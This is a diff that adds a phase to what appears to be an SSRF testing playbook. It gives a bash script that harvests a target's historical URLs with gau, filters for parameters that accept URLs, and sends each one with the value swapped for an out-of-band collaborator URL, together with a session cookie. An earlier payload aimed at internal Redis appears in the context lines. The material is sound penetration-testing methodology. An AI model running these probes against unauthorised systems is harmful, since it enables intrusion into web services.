@@ -318,11 +318,44 @@ curl -s -X POST "${SSRF_ENDPOINT}" \
     -d '{"url": "http://0.0.0.0:6379/"}' | jq .
 ```
 
+## Phase 9: gau — find historical endpoints that may expose SSRF injection points
+
+```bash
+TARGET_DOMAIN="target.example.com"
+SESSION="<your-session-cookie>"
+
+# gau fetches URLs from Wayback Machine, Common Crawl, AlienVault OTX
+# Historical URLs often include debug/legacy endpoints still alive on the server
+
+gau "$TARGET_DOMAIN" --threads 5 --timeout 15 2>/dev/null \
+    | grep -iE "url=|image_url=|fetch=|import_url=|load=|redirect=|callback=|webhook=|notify_url=|page=|source=" \
+    | sort -u \
+    | head -30
+
+# Save all URLs for broader analysis
+gau "$TARGET_DOMAIN" --threads 5 2>/dev/null | sort -u > /tmp/gau_urls.txt
+echo "Total historical URLs: $(wc -l < /tmp/gau_urls.txt)"
+
+# Filter for URL-accepting parameters (prime SSRF candidates)
+grep -iP "[?&](url|image_url|fetch|import|load|redirect|callback|webhook|notify_url|page_url|pdf_url|source|uri|link|href|src)=" \
+    /tmp/gau_urls.txt | sort -u
+
+# Test each SSRF candidate with collaborator URL
+COLLAB_URL="https://<your-id>.oast.pro"
+grep -iP "[?&](url|image_url|fetch|import)=" /tmp/gau_urls.txt | sort -u | while read gau_url; do
+    # Replace parameter value with collaborator URL
+    ssrf_test=$(echo "$gau_url" | sed -E 's/(url|image_url|fetch|import)=[^&]*/\1='"${COLLAB_URL}"'/gI')
+    curl -s "$ssrf_test" -H "Cookie: session=${SESSION}" -o /dev/null --max-time 5
+done
+echo "Sent SSRF probes — check interactsh-client for DNS/HTTP callbacks"
+```
+
 ## Tools
 
 | Tool | Use | Notes |
 |------|-----|-------|
 | interactsh-client | OOB DNS/HTTP callback to confirm blind SSRF | Available after rebuild |
+| gau | Fetch historical URLs to find SSRF injection points | Available after rebuild |
 | curl | SSRF payload delivery, bypass testing | Always available |
 | nuclei | SSRF templates (`nuclei -t vulnerabilities/ssrf/`) | Available in image |
 | dnsx | DNS resolution for bypass validation | Available after rebuild |
